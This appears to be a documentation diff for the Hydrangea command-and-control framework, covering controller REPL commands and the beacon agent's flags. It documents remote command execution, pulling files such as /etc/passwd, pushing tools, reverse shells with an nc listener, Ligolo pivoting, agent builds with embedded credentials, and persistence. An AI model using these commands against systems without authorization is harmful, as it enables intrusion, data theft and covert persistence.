@@ -2,10 +2,39 @@
 
 ---
 
+## Starting the Controller
+
+```bash
+# Basic connection
+poetry run hydrangea-ctl --host 127.0.0.1 --port 9000 --auth-token supersecret
+
+# With TLS (fingerprint from the server startup banner)
+poetry run hydrangea-ctl --host 127.0.0.1 --port 9000 --auth-token supersecret \
+  --tls --tls-fingerprint AA:BB:CC:...
+
+# A fingerprint alone implies --tls
+poetry run hydrangea-ctl --port 9000 --auth-token supersecret \
+  --tls-fingerprint AA:BB:CC:...
+
+# Auto-start a server instance then open the REPL
+poetry run hydrangea-ctl --port 9000 --auth-token supersecret --start-srv
+
+# UI flags
+poetry run hydrangea-ctl --port 9000 --auth-token supersecret \
+  --no-color --no-banner --quiet
+```
+
+The controller probes the server with a `clients` call before entering the REPL. If the server is unreachable or rejects the token, it exits immediately with an error. REPL history is persisted to `~/.hydrangea_history`.
+
+---
+
+## REPL Commands
+
+---
+
 ## use
 
-Set the active client context for subsequent commands.
-If no `--client` is provided on other commands, this one will be used.
+Set the active client context for subsequent commands. While a client is active, `--client` can be omitted from all other commands.
 
 **Arguments**
 
@@ -13,25 +42,24 @@ If no `--client` is provided on other commands, this one will be used.
 
 **Examples**
 
-```bash
+```
 >> use laptop1
->> list --path /var/log
+>> list --path /var/log        # targets laptop1 implicitly
 ```
 
 ---
 
 ## unuse
 
-Clear the active client.
-If a client ID is given, it only clears if it matches the current one.
+Clear the active client. If an ID is given, it only clears when that ID matches the current context.
 
 **Arguments**
 
-* `client` (optional) – ID to unuse.
+* `client` (optional) – ID to unuse (must match current context to take effect).
 
 **Examples**
 
-```bash
+```
 >> unuse
 >> unuse laptop1
 ```
@@ -44,7 +72,7 @@ List all currently connected clients.
 
 **Examples**
 
-```bash
+```
 >> clients
 ```
 
@@ -52,15 +80,15 @@ List all currently connected clients.
 
 ## ping
 
-Send a ping to a client.
+Send a PING to a client. The server queues the PING; there is no blocking wait for a PONG.
 
 **Arguments**
 
-* `--client <id>` (optional) – Target client. Uses context if omitted.
+* `--client <id>` (optional) – Target client. Uses active context if omitted.
 
 **Examples**
 
-```bash
+```
 >> ping --client laptop1
 >> use laptop1
 >> ping
@@ -76,72 +104,83 @@ List a directory on the client.
 
 * `--client <id>` (optional)
 * `--path <p>` (default: `.`)
-* `--wait` – Wait for result and display
-* `--timeout <sec>` – When using `--wait` (default: 10)
+* `--wait` – Block and display results immediately.
+* `--timeout <sec>` – Used with `--wait`. Default: 10.
 
 **Examples**
 
-```bash
+```
 >> list --client laptop1 --path /etc
 >> list --wait --path /var/log
+>> list --wait --path C:\Users --timeout 20
 ```
+
+Without `--wait`, the order is queued and the controller returns `QUEUED` immediately. Results are written to the server log.
 
 ---
 
 ## pull
 
-Pull a file from the client to the server.
+Pull a file from the client to the server's storage.
 
 **Arguments**
 
 * `--client <id>` (optional)
-* `--src <path>` – File on the client
-* `--dest <path>` – Save path on the server
+* `--src <path>` – File path on the client (absolute or relative to client root).
+* `--dest <path>` – Save path on the server. Relative paths land in `server_storage/<client_id>/`.
 
 **Examples**
 
-```bash
->> pull --client laptop1 --src /etc/hosts --dest ./hosts.copy
 ```
+>> pull --client laptop1 --src /etc/passwd --dest passwd.copy
+>> pull --src C:\Users\user\secret.txt --dest /tmp/secret.txt
+```
+
+Pull is always fire-and-forget (`QUEUED`). The file appears on the server once the client processes the order.
 
 ---
 
 ## push
 
-Push a local file from the controller to a client.
+Push a local file from the controller machine to a client.
 
 **Arguments**
 
 * `--client <id>` (optional)
-* `--src <path>` – Local file on controller
-* `--dest <path>` – Destination path on client
+* `--src <path>` – Local file to send.
+* `--dest <path>` – Destination path on the client (absolute or relative to client root).
 
 **Examples**
 
-```bash
+```
 >> push --client laptop1 --src ./script.sh --dest /tmp/script.sh
+>> push --src ./tool.exe --dest C:\Windows\Temp\tool.exe
 ```
 
 ---
 
 ## exec
 
-Execute a system command on the client.
+Execute a command on the client and wait for the result.
 
 **Arguments**
 
 * `--client <id>` (optional)
-* `--command <cmd>` – String or JSON list
-* `--shell` – Run via shell
-* `--cwd <dir>` – Working directory
-* `--timeout <sec>` – Default: 30
+* `--command <cmd>` – Command string or JSON array (e.g. `'["ls","-la"]'`).
+* `--shell` – Run via the platform shell (`cmd.exe /C` on Windows, `/bin/sh -lc` on Unix).
+* `--cwd <dir>` – Working directory on client.
+* `--timeout <sec>` – Default: 30.
 
 **Examples**
 
-```bash
->> exec --client laptop1 --command "uname -a" --shell
->> exec --command '["ls","-la"]'
 ```
+>> exec --command "uname -a" --shell
+>> exec --command '["cat", "/etc/hostname"]'
+>> exec --command "ipconfig /all" --shell --client win-box
+>> exec --command "long_script.sh" --shell --timeout 120 --cwd /opt
+```
+
+Output is printed in a table with `rc`, `stdout`, and `stderr`. `rc = -1` means the process timed out or failed to start.
 
 ---
 
@@ -156,95 +195,124 @@ Fetch system/session information from a client.
 
 **Examples**
 
-```bash
+```
 >> session --client laptop1
 >> session
 ```
 
----
-
-## build-client
-
-Compile Go clients with server details embedded.
-
-**Arguments**
-
-* `--server-host <host>`
-* `--server-port <port>`
-* `--build-auth-token <token>`
-* `--client-id <id>`
-* `--out <dir>` – Default: `./dist`
-* `--os <linux|windows>` (repeatable)
-* `--arch <amd64|arm64>` – Default: amd64
-
-**Examples**
-
-```bash
->> build-client --server-host 10.0.0.1 --server-port 9000 \
-   --build-auth-token secret --os linux --os windows
-```
-
----
-
-## server-status
-
-Check the server’s health.
-
-**Examples**
-
-```bash
->> server-status
-```
+Returns: platform, OS, Go version, architecture, PID, username, hostname, cwd, root base, and executable path.
 
 ---
 
 ## reverse-shell
 
-Start a reverse shell from a client back to the controller.
+Tell a client to connect back as a reverse shell.
 
 **Arguments**
 
-* `controller_addr <host:port>`
+* `controller_addr` – `host:port` to dial back (your listener address).
 * `--client <id>` (optional)
 
 **Examples**
 
-```bash
->> reverse-shell 127.0.0.1:4444 --client laptop1
 ```
+>> reverse-shell 192.168.1.10:4444 --client laptop1
+```
+
+> **Start your listener before issuing this command.** The agent dials immediately on receiving the order.
+
+The shell is spawned in a background goroutine on the agent — the C2 connection stays alive. Use `nc -lvnp 4444` or any standard reverse shell listener.
 
 ---
 
 ## port-forward
 
-Upload and run a Ligolo agent for port forwarding.
+Upload a Ligolo agent binary to the client and launch it.
 
 **Arguments**
 
-* `--ligolo-path <path>` – Path to Ligolo binary
-* `--connect-args "<args>"` – Passed to `--connect`
+* `--ligolo-path <path>` – Path to the Ligolo binary on the controller machine.
+* `--connect-args "<args>"` – Arguments passed after `--connect` to the Ligolo agent.
 * `--client <id>` (optional)
 
 **Examples**
 
-```bash
->> port-forward --ligolo-path ./ligolo --connect-args "127.0.0.1:1000 -slefcert" --client laptop1
 ```
+>> port-forward --ligolo-path ./ligolo-ng_agent_linux_amd64 \
+     --connect-args "10.0.0.5:11601 -selfcert" --client laptop1
+```
+
+Internally, the controller first `push`es the binary (landing it relative to the client's root), then sends a `PORT_FORWARD` order. The agent sets executable permissions on Unix and starts the process detached.
+
+---
+
+## build-client
+
+Compile Go agents with server details embedded at build time.
+
+**Arguments**
+
+* `--server-host <host>` – Defaults to the controller's `--host`.
+* `--server-port <port>` – Defaults to the controller's `--port`.
+* `--build-auth-token <token>` – Defaults to the controller's `--auth-token`.
+* `--client-id <id>` – Leave empty to use hostname at runtime.
+* `--out <dir>` – Output directory. Default: `./dist`.
+* `--os <linux|windows>` (repeatable) – Defaults to both if omitted.
+* `--arch <amd64|arm64>` – Default: `amd64`.
+* `--build-tls` – Bake `DefaultTLSEnabled=true` into the binary.
+* `--build-tls-fingerprint <hex>` – Bake TLS fingerprint; implies `--build-tls`.
+* `--agent-path <path>` – Use a custom Go agent source tree instead of `./client/go`.
+
+**Examples**
+
+```
+# Plain TCP agents for both Linux and Windows
+>> build-client --server-host 10.0.0.5 --server-port 9000 \
+     --build-auth-token supersecret --os linux --os windows
+
+# TLS-pinned agents (fingerprint from server banner)
+>> build-client --server-host 10.0.0.5 --server-port 9000 \
+     --build-auth-token supersecret \
+     --build-tls --build-tls-fingerprint AA:BB:CC:... \
+     --os linux --os windows
+
+# ARM64 Linux only
+>> build-client --server-host 10.0.0.5 --server-port 9000 \
+     --build-auth-token supersecret --os linux --arch arm64
+```
+
+Output files are named `hydrangea-client-<os>-<arch>[.exe]` and placed in `--out` (resolved relative to the REPL's working directory, not the Go source tree).
+
+---
+
+## server-status
+
+Show the server's health and recent log tail.
+
+**Examples**
+
+```
+>> server-status
+```
+
+Returns: status (`running`), connected agent count, and last 10 log entries from the server's in-memory buffer.
 
 ---
 
 ## local
 
-Run a local shell command on the controller machine.
+Run a local shell command on the controller machine (5-minute timeout).
 
 **Arguments**
 
-* `local_command` – The command to run
+* `local_command` – The command to run (passed to the system shell).
 
 **Examples**
 
-```bash
->> local ls -la
+```
+>> local ls -la ./dist
+>> local nc -lvnp 4444
+>> local openssl x509 -in hydrangea.crt -noout -fingerprint -sha256
 ```
 
 ---
@@ -255,9 +323,10 @@ Show help for all commands or a specific one.
 
 **Examples**
 
-```bash
+```
 >> help
 >> help exec
+>> help build-client
 ```
 
 ---
@@ -268,22 +337,26 @@ Exit the REPL console.
 
 **Examples**
 
-```bash
+```
 >> quit
 >> exit
 ```
 
-# Hydrangea Beacon – Command Reference
+---
+
+# Hydrangea Agent — CLI Reference
 
 ```
 ./hydrangea-client-linux-amd64 -h
 Usage of ./hydrangea-client-linux-amd64:
   -auth-token string
-        Auth token (default "secret")
+        Auth token (default "supersecret")
   -client-id string
-        Client ID (default: hostname) (default "default")
+        Client ID (default: hostname) (default "default-hydrangea-beacon")
   -debug
         Print debug info and exit
+  -device-info
+        Print device information and exit
   -persist
         Schedule persistence on the system (requires appropriate permissions)
   -port int
@@ -294,34 +367,41 @@ Usage of ./hydrangea-client-linux-amd64:
         Server IP/host (default "127.0.0.1")
   -test-connection
         Test connection to server and exit
+  -tls
+        Connect to server using TLS
+  -tls-fingerprint string
+        Expected SHA-256 fingerprint of server TLS cert (hex, colons optional); implies -tls
 ```
 
 ---
 
-## connect
+## connect (default)
 
-Default function of Hydrangea beacon. Attempts to connect to the server with the provided information given during beacon build. Those parameters can be partially or completly overwritten with flags.
+Run the beacon loop with the embedded or overridden connection parameters. Reconnects automatically with jitter on disconnect.
 
 **Examples**
 
 ```bash
-# connection loop with build parameters
-$ ./hydrangea-beacon 
+# Use baked-in parameters
+./hydrangea-client
 
-# connection loop with partially overwritten parameters
-$ ./hydrangea-beacon -auth-token NewAuthToken123 -port 8888
+# Override specific parameters
+./hydrangea-client --auth-token NewToken123 --port 8888
+
+# TLS connection with fingerprint pinning
+./hydrangea-client --tls --tls-fingerprint AA:BB:CC:...
 ```
 
 ---
 
 ## debug
 
-Print the current connection configuration of the beacon.
+Print current connection parameters and exit. Verifies what was baked in at build time.
 
 **Examples**
 
 ```bash
-$ ./hydrangea-beacon -debug
+$ ./hydrangea-client --debug
 Server: 127.0.0.1
 Port: 9000
 Auth Token: secret
@@ -331,44 +411,47 @@ Root: .
 
 ---
 
-## test-connection
+## device-info
 
-Attempts to connect to the server but disconnect directly after. This is only to see if server is reachable. Works just like the normal connection behavior.
+Gather detailed system information from the host and exit. See the [Agents page](agents.md#device-info) for the full list of collected fields.
 
 **Examples**
 
 ```bash
-# Test connection with build parameters
-$ ./hydrangea-beacon -test-connection
-
-# Test connection with partially overwritten parameters
-$ ./hydrangea-beacon -auth-token NewAuthToken123 -port 8888 -test-connection
+./hydrangea-client --device-info
 ```
+
+---
+
+## test-connection
+
+Perform a single `REGISTER` handshake and exit. Uses a temporary `test-connection-<N>` client ID that the server acknowledges without storing a session. Exit code is `0` on success, `1` on failure.
+
+**Examples**
+
+```bash
+# Test with baked-in parameters
+./hydrangea-client --test-connection
+
+# Test with TLS
+./hydrangea-client --tls --tls-fingerprint AA:BB:CC:... --test-connection
+
+# Test with overridden parameters
+./hydrangea-client --auth-token NewToken123 --port 8888 --test-connection
+```
+
 ---
 
 ## persist
 
-Installs system persistence on the current device. The parameters given to the persistence system can also be overwritten.
+Install system persistence and exit. Connection parameters (including TLS flags if active) are embedded in the persistence entry.
 
 **Examples**
 
 ```bash
-# Persist with build parameters
-$ ./hydrangea-beacon -persist
+# Persist with baked-in parameters
+./hydrangea-client --persist
 
-# Persist with partially overwritten parameters
-$ ./hydrangea-beacon -auth-token NewAuthToken123 -port 8888 -persist
+# Persist with overridden parameters
+./hydrangea-client --auth-token NewToken123 --port 8888 --tls --persist
 ```
----
-
-## device-info
-
-Gathers for you the important information you might need on the beaconed device. Most of them can be gather from the CTL with command `session` and `exec`, but this one speeds up the process.
-
-**Examples**
-
-```bash
-# Gather information
-$ ./hydrangea-beacon -device-info
-```
----
